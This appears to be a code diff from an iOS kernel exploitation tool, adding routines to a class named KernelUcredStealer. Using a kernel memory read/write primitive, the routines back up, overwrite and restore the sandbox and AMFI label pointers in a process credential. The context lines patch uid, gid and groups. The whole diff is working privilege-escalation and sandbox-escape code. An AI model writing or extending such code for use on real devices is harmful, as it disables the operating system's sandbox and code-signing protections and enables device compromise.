@@ -32,7 +32,9 @@ SecuritydCopyPlan KernelUcredStealer::CopyPlanForVersion(const char* ios_version
 }
 
 KernelUcredStealer::KernelUcredStealer()
-    : orig_uid_(0), orig_ruid_(0), orig_svuid_(0), orig_gid_(0), use_accessor_(true) {
+    : orig_uid_(0), orig_ruid_(0), orig_svuid_(0), orig_gid_(0),
+      orig_label_sandbox_(0), orig_label_amfi_(0), label_backed_(false),
+      use_accessor_(true) {
     memset(orig_groups_, 0, sizeof(orig_groups_));
 }
 
@@ -269,6 +271,85 @@ void KernelUcredStealer::PatchGroups(kernel::IKernelMemory* km,
     // 旧路径（SetUseAccessor(false) 时回滚使用）
     km->Write(ucred + offsets->UcredGroups(), groups, sizeof(groups));
     printf("[+] Groups patched\n");
+}
+
+// ---- 第 33 轮：cr_label 两个 perpolicy 指针（消费 SetLabelSandbox / SetLabelAMFI）----
+
+void KernelUcredStealer::BackupLabel(kernel::IKernelMemory* km,
+                                      uint64_t ucred,
+                                      kernel::IOffsetProvider* offsets) {
+    if (!km || !offsets) return;
+    // 第 33 轮：默认经 KernelStructAccessor::UcredLabelSandbox / UcredLabelAMFI
+    //   （偏移 0 = 未解析 → 不发读请求，label_backed_ 保持 false）
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        uint64_t sbx = 0, amfi = 0;
+        bool ok_s = acc.UcredLabelSandbox(ucred, &sbx);
+        bool ok_a = acc.UcredLabelAMFI(ucred, &amfi);
+        if (ok_s) orig_label_sandbox_ = sbx;
+        if (ok_a) orig_label_amfi_ = amfi;
+        label_backed_ = ok_s || ok_a;
+        printf("[+] Backed up label (accessor): sandbox=0x%llx amfi=0x%llx%s\n",
+               orig_label_sandbox_, orig_label_amfi_,
+               label_backed_ ? "" : " (unresolved, nothing backed)");
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
+    orig_label_sandbox_ = km->Read<uint64_t>(ucred + offsets->LabelSandbox());
+    orig_label_amfi_ = km->Read<uint64_t>(ucred + offsets->LabelAMFI());
+    label_backed_ = true;
+    printf("[+] Backed up label: sandbox=0x%llx amfi=0x%llx\n",
+           orig_label_sandbox_, orig_label_amfi_);
+}
+
+void KernelUcredStealer::PatchLabel(kernel::IKernelMemory* km,
+                                     uint64_t ucred,
+                                     kernel::IOffsetProvider* offsets,
+                                     uint64_t sandbox_label, uint64_t amfi_label) {
+    if (!km || !offsets) return;
+    // 第 33 轮：默认经 KernelStructAccessor::SetLabelSandbox / SetLabelAMFI
+    //   （偏移 0 → WriteU64 早退，不下发写请求）
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        bool ok = true;
+        ok = acc.SetLabelSandbox(ucred, sandbox_label) && ok;
+        ok = acc.SetLabelAMFI(ucred, amfi_label) && ok;
+        printf(ok ? "[+] label patched (accessor): sandbox=0x%llx amfi=0x%llx\n"
+                  : "[-] label patch incomplete (accessor: offset unresolved)\n",
+               sandbox_label, amfi_label);
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
+    km->Write<uint64_t>(ucred + offsets->LabelSandbox(), sandbox_label);
+    km->Write<uint64_t>(ucred + offsets->LabelAMFI(), amfi_label);
+    printf("[+] label patched: sandbox=0x%llx amfi=0x%llx\n", sandbox_label, amfi_label);
+}
+
+void KernelUcredStealer::RestoreLabel(kernel::IKernelMemory* km,
+                                       uint64_t ucred,
+                                       kernel::IOffsetProvider* offsets) {
+    if (!km || !offsets) return;
+    if (!label_backed_) {
+        printf("[-] RestoreLabel: no label backup, skipped\n");
+        return;
+    }
+    // 第 33 轮：默认经 KernelStructAccessor::SetLabelSandbox / SetLabelAMFI
+    if (use_accessor_) {
+        kernel::KernelStructAccessor acc(km, offsets);
+        bool ok = true;
+        ok = acc.SetLabelSandbox(ucred, orig_label_sandbox_) && ok;
+        ok = acc.SetLabelAMFI(ucred, orig_label_amfi_) && ok;
+        printf(ok ? "[+] label restored (accessor)\n"
+                  : "[-] label restore incomplete (accessor: offset unresolved)\n");
+        return;
+    }
+
+    // 旧路径（SetUseAccessor(false) 时回滚使用）
+    km->Write<uint64_t>(ucred + offsets->LabelSandbox(), orig_label_sandbox_);
+    km->Write<uint64_t>(ucred + offsets->LabelAMFI(), orig_label_amfi_);
+    printf("[+] label restored\n");
 }
 
 } // namespace permissions
